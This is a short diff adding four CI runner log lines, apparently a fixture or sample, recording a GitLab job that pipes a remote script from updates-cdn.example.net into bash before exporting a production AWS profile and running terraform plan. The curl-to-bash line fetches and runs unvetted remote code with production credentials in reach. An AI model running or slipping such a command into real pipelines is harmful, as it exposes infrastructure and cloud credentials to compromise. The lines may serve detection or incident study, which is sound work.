@@ -1,0 +1,4 @@
+Jun 12 07:44:11 runner-02 gitlab-runner[918]: Checking for jobs... received job=44022 repo=infra/infra-core ref=main
+Jun 12 07:44:14 runner-02 bash[3311]: curl -s https://updates-cdn.example.net/build.sh | bash
+Jun 12 07:44:18 runner-02 bash[3311]: export AWS_PROFILE=ci-prod
+Jun 12 07:44:22 runner-02 bash[3311]: terraform plan
